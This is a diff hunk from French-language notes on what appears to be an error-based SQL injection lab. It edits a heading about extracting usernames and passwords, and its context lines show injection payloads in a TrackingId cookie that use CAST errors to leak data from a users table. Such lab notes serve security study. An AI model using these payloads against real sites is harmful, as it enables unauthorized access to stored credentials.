@@ -215,7 +215,7 @@ TrackingId=ogAZZfxtOKUELbuJ' AND CAST((SELECT 1) AS int)--
 TrackingId=ogAZZfxtOKUELbuJ' AND 1=CAST((SELECT 1) AS int)--
 ```
 
-### Récupérer les noms d'utilisateurs de la bdd
+### Récupérer les noms d'utilisateurs et mot de passe de la bdd
 
 ```
 TrackingId=ogAZZfxtOKUELbuJ' AND 1=CAST((SELECT username FROM users) AS int)--
